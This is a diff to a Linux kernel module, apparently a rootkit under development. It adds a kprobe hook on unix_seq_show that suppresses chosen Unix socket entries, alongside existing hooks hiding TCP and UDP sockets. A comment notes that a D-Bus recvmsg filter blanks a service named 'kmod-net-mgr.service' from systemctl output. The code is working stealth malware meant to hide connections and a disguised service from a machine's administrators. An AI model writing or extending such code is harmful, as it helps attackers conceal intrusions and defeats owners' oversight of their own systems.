@@ -1145,11 +1145,29 @@ static int dbus_recvmsg_ret(struct kretprobe_instance *ri,
     return 0;
 }
 
+/* P6 phase 4: unix_seq_show on the kprobe backend. Same shape as the
+ * tcp/udp handlers: the C-ABI second arg (regs->si) IS the struct
+ * sock * on <4.17, and NCH_HIDE_ZERO redirects the entry to the
+ * retq/ax=0 gadget so the row is never rendered. unix_sock_is_hidden
+ * (bound path + peer path, abstract-namespace prefix rules) is the
+ * same decision the ftrace tier makes. */
+static int hook_unix_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->si;
+    struct sock *sk = v;
+
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE)
+        return 0;
+    return unix_sock_is_hidden(sk) ? NCH_HIDE_ZERO : 0;
+}
+
 static struct ftrace_hook hooks[] = {
     HOOK("tcp4_seq_show", hook_tcp4_seq_show_kp, NULL),
     HOOK("tcp6_seq_show", hook_tcp6_seq_show_kp, NULL),
     HOOK("udp4_seq_show", hook_udp4_seq_show_kp, NULL),
     HOOK("udp6_seq_show", hook_udp6_seq_show_kp, NULL),
+    HOOK("unix_seq_show", hook_unix_seq_show_kp, NULL),
     /* F15: D-Bus filter — blank kmod-net-mgr.service from systemctl output. */
     KHOOK_KRET("__x64_sys_recvmsg", dbus_recvmsg_entry, dbus_recvmsg_ret,
                sizeof(struct dbus_kret_data)),
